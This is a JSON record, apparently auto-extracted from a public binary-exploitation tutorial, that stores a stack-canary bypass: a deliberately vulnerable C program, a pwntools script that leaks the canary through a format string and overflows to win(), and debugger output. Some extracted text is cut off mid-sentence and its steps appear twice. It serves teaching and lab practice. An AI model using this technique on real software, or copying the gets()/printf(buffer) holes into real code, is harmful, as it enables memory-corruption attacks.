@@ -1,0 +1,193 @@
+{
+  "id": "ir0nstone-cybersec-notes-ffda92bb11f6",
+  "technique_id": "TECH-99FCB06C66A52785",
+  "name": "Stack Canaries",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "This is quite broad and will differ from binary to binary, but the main aim is to read the value. The simplest option is using format string if it is present - the canary, like other local variables, is on the stack, so if we can leak values off the stack it's easy.",
+  "concept": "This is quite broad and will differ from binary to binary, but the main aim is to read the value. The simplest option is using format string if it is present - the canary, like other local variables, is on the stack, so if we can leak values off the stack it's easy.",
+  "objective": "Reproduce the documented solution for Stack Canaries and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Source",
+    "32-bit",
+    "32-bit (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/canaries.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/canaries.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:04.642265+00:00",
+    "content_sha256": "6fa3a3696482690af09c5de52660cf6bf2353a82cfd7e45370ba33b9a8975af2",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "1e27f4d8ec5685df4771e3de630da296843b292d0a69f7838b702332c0b62b0f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/canaries.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/canaries.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:04.642298+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Stack Canaries",
+      "encoding",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "The source is very simple - it gives you a format string vulnerability, then a buffer overflow vulnerability. The format string we can use to leak the canary value, then we can use that value to overwrite the canary with itself. This way, we can overflow past the canary but not trigger the check as its value remains constant. And of course, we just have to run win().",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n\nvoid vuln() {\n    char buffer[64];\n\n    puts(\"Leak me\");\n    gets(buffer);\n\n    printf(buffer);\n    puts(\"\");\n\n    puts(\"Overflow me\");\n    gets(buffer);\n}\n\nint main() {\n    vuln();\n}\n\nvoid win() {\n    puts(\"You won!\");\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "32-bit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "32-bit",
+      "phase": "analysis",
+      "title": "32-bit",
+      "action": "{% file src=\"../../.gitbook/assets/canary-32.zip\" caption=\"Canary - 32-bit\" %} First let's check there is a canary: Yup, there is. Now we need to calculate at what offset the canary is at, and to do this we'll use radare2. The last value there is the canary. We can tell because it's roughly 64 bytes after the \"buffer start\", which should be close to the end of the buffer. Additionally, it ends in 00 and looks very random, unlike the libc and stack addresses that start with f7 and ff. If we count",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-32')\n\nlog.info(p.clean())\np.sendline('%23$p')\n\ncanary = int(p.recvline(), 16)\nlog.success(f'Canary: {hex(canary)}')",
+      "language": "python",
+      "tool": "",
+      "expected": "$ pwn checksec vuln-32 \n[*] 'vuln-32'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n...\n$ r2 -d -A vuln-32\n\n[0xf7f2e0b0]> db 0x080491d7\n[0xf7f2e0b0]> dc\nLeak me\n%p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n0xffd7cd60  0xffd7cd7c 0xffd7cdec 0x00000002 0x0804919e  |...............\n0xffd7cd70  0x08048034 0x00000000 0xf7f57000 0x00007025  4........p..%p..\n0xffd7cd80  0x00000000 0x00000000 0x08048034 0xf7f02a28  ........4...(*..\n0xffd7cd90  0xf7f01000 0xf7f3e080 0x00000000 0xf7d53ade  .............:..\n0xffd7cda0  0xf7f013fc 0xffffffff 0x00000000 0x080492cb  ................\n0xffd7cdb0  0x00000001 0xffd7ce84 0xffd7ce8c 0xadc70e00  ................\n...\n$./vuln-32\n\nLeak me\n%23$p %24$p %25$p\n0xa4a50300 0xf7fae080 (nil)\n...\n$ python3 exploit.py \n[+] Starting local process './vuln-32': pid 14019\n[*] b'Leak me\\n'\n[+] Canary: 0xcc987300\n...\n$ r2 -d -A vuln-32\n[0xf7fbb0b0]> db 0x080491d7\n[0xf7fbb0b0]> dc\nLeak me\n%23$p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n[...]\n0xffea8af0  0x00000001 0xffea8bc4 0xffea8bcc 0xe1f91c00\n...\n[0x080491d7]> db 0x0804920f\n[0x080491d7]> dc\n0xe1f91c00\nOver",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "32-bit-command-2",
+      "phase": "analysis",
+      "title": "32-bit (command 2)",
+      "action": "{% file src=\"../../.gitbook/assets/canary-32.zip\" caption=\"Canary - 32-bit\" %} First let's check there is a canary: Yup, there is. Now we need to calculate at what offset the canary is at, and to do this we'll use radare2. The last value there is the canary. We can tell because it's roughly 64 bytes after the \"buffer start\", which should be close to the end of the buffer. Additionally, it ends in 00 and looks very random, unlike the libc and stack addresses that start with f7 and ff. If we count",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-32')\n\nlog.info(p.clean())\np.sendline('%23$p')\n\ncanary = int(p.recvline(), 16)\nlog.success(f'Canary: {hex(canary)}')\n\npayload = b'A' * 64\npayload += p32(canary)  # overwrite canary with original value to not trigger\npayload += b'A' * 12    # pad to return pointer\npayload += p32(0x08049245)\n\np.clean()\np.sendline(payload)\n\nprint(p.clean().decode('latin-1'))",
+      "language": "python",
+      "tool": "",
+      "expected": "$ pwn checksec vuln-32 \n[*] 'vuln-32'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n...\n$ r2 -d -A vuln-32\n\n[0xf7f2e0b0]> db 0x080491d7\n[0xf7f2e0b0]> dc\nLeak me\n%p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n0xffd7cd60  0xffd7cd7c 0xffd7cdec 0x00000002 0x0804919e  |...............\n0xffd7cd70  0x08048034 0x00000000 0xf7f57000 0x00007025  4........p..%p..\n0xffd7cd80  0x00000000 0x00000000 0x08048034 0xf7f02a28  ........4...(*..\n0xffd7cd90  0xf7f01000 0xf7f3e080 0x00000000 0xf7d53ade  .............:..\n0xffd7cda0  0xf7f013fc 0xffffffff 0x00000000 0x080492cb  ................\n0xffd7cdb0  0x00000001 0xffd7ce84 0xffd7ce8c 0xadc70e00  ................\n...\n$./vuln-32\n\nLeak me\n%23$p %24$p %25$p\n0xa4a50300 0xf7fae080 (nil)\n...\n$ python3 exploit.py \n[+] Starting local process './vuln-32': pid 14019\n[*] b'Leak me\\n'\n[+] Canary: 0xcc987300\n...\n$ r2 -d -A vuln-32\n[0xf7fbb0b0]> db 0x080491d7\n[0xf7fbb0b0]> dc\nLeak me\n%23$p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n[...]\n0xffea8af0  0x00000001 0xffea8bc4 0xffea8bcc 0xe1f91c00\n...\n[0x080491d7]> db 0x0804920f\n[0x080491d7]> dc\n0xe1f91c00\nOver",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "The source is very simple - it gives you a format string vulnerability, then a buffer overflow vulnerability. The format string we can use to leak the canary value, then we can use that value to overwrite the canary with itself. This way, we can overflow past the canary but not trigger the check as its value remains constant. And of course, we just have to run win().",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n\nvoid vuln() {\n    char buffer[64];\n\n    puts(\"Leak me\");\n    gets(buffer);\n\n    printf(buffer);\n    puts(\"\");\n\n    puts(\"Overflow me\");\n    gets(buffer);\n}\n\nint main() {\n    vuln();\n}\n\nvoid win() {\n    puts(\"You won!\");\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "32-bit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "32-bit",
+      "phase": "analysis",
+      "title": "32-bit",
+      "action": "{% file src=\"../../.gitbook/assets/canary-32.zip\" caption=\"Canary - 32-bit\" %} First let's check there is a canary: Yup, there is. Now we need to calculate at what offset the canary is at, and to do this we'll use radare2. The last value there is the canary. We can tell because it's roughly 64 bytes after the \"buffer start\", which should be close to the end of the buffer. Additionally, it ends in 00 and looks very random, unlike the libc and stack addresses that start with f7 and ff. If we count",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-32')\n\nlog.info(p.clean())\np.sendline('%23$p')\n\ncanary = int(p.recvline(), 16)\nlog.success(f'Canary: {hex(canary)}')",
+      "language": "python",
+      "tool": "",
+      "expected": "$ pwn checksec vuln-32 \n[*] 'vuln-32'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n...\n$ r2 -d -A vuln-32\n\n[0xf7f2e0b0]> db 0x080491d7\n[0xf7f2e0b0]> dc\nLeak me\n%p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n0xffd7cd60  0xffd7cd7c 0xffd7cdec 0x00000002 0x0804919e  |...............\n0xffd7cd70  0x08048034 0x00000000 0xf7f57000 0x00007025  4........p..%p..\n0xffd7cd80  0x00000000 0x00000000 0x08048034 0xf7f02a28  ........4...(*..\n0xffd7cd90  0xf7f01000 0xf7f3e080 0x00000000 0xf7d53ade  .............:..\n0xffd7cda0  0xf7f013fc 0xffffffff 0x00000000 0x080492cb  ................\n0xffd7cdb0  0x00000001 0xffd7ce84 0xffd7ce8c 0xadc70e00  ................\n...\n$./vuln-32\n\nLeak me\n%23$p %24$p %25$p\n0xa4a50300 0xf7fae080 (nil)\n...\n$ python3 exploit.py \n[+] Starting local process './vuln-32': pid 14019\n[*] b'Leak me\\n'\n[+] Canary: 0xcc987300\n...\n$ r2 -d -A vuln-32\n[0xf7fbb0b0]> db 0x080491d7\n[0xf7fbb0b0]> dc\nLeak me\n%23$p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n[...]\n0xffea8af0  0x00000001 0xffea8bc4 0xffea8bcc 0xe1f91c00\n...\n[0x080491d7]> db 0x0804920f\n[0x080491d7]> dc\n0xe1f91c00\nOver",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "32-bit-command-2",
+      "phase": "analysis",
+      "title": "32-bit (command 2)",
+      "action": "{% file src=\"../../.gitbook/assets/canary-32.zip\" caption=\"Canary - 32-bit\" %} First let's check there is a canary: Yup, there is. Now we need to calculate at what offset the canary is at, and to do this we'll use radare2. The last value there is the canary. We can tell because it's roughly 64 bytes after the \"buffer start\", which should be close to the end of the buffer. Additionally, it ends in 00 and looks very random, unlike the libc and stack addresses that start with f7 and ff. If we count",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-32')\n\nlog.info(p.clean())\np.sendline('%23$p')\n\ncanary = int(p.recvline(), 16)\nlog.success(f'Canary: {hex(canary)}')\n\npayload = b'A' * 64\npayload += p32(canary)  # overwrite canary with original value to not trigger\npayload += b'A' * 12    # pad to return pointer\npayload += p32(0x08049245)\n\np.clean()\np.sendline(payload)\n\nprint(p.clean().decode('latin-1'))",
+      "language": "python",
+      "tool": "",
+      "expected": "$ pwn checksec vuln-32 \n[*] 'vuln-32'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n...\n$ r2 -d -A vuln-32\n\n[0xf7f2e0b0]> db 0x080491d7\n[0xf7f2e0b0]> dc\nLeak me\n%p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n0xffd7cd60  0xffd7cd7c 0xffd7cdec 0x00000002 0x0804919e  |...............\n0xffd7cd70  0x08048034 0x00000000 0xf7f57000 0x00007025  4........p..%p..\n0xffd7cd80  0x00000000 0x00000000 0x08048034 0xf7f02a28  ........4...(*..\n0xffd7cd90  0xf7f01000 0xf7f3e080 0x00000000 0xf7d53ade  .............:..\n0xffd7cda0  0xf7f013fc 0xffffffff 0x00000000 0x080492cb  ................\n0xffd7cdb0  0x00000001 0xffd7ce84 0xffd7ce8c 0xadc70e00  ................\n...\n$./vuln-32\n\nLeak me\n%23$p %24$p %25$p\n0xa4a50300 0xf7fae080 (nil)\n...\n$ python3 exploit.py \n[+] Starting local process './vuln-32': pid 14019\n[*] b'Leak me\\n'\n[+] Canary: 0xcc987300\n...\n$ r2 -d -A vuln-32\n[0xf7fbb0b0]> db 0x080491d7\n[0xf7fbb0b0]> dc\nLeak me\n%23$p\nhit breakpoint at: 80491d7\n[0x080491d7]> pxw @ esp\n[...]\n0xffea8af0  0x00000001 0xffea8bc4 0xffea8bcc 0xe1f91c00\n...\n[0x080491d7]> db 0x0804920f\n[0x080491d7]> dc\n0xe1f91c00\nOver",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "checksec",
+    "strings",
+    "file",
+    "radare2"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:04.954109+00:00",
+  "updated_at": "2026-11-26T14:19:12.619879+00:00"
+}
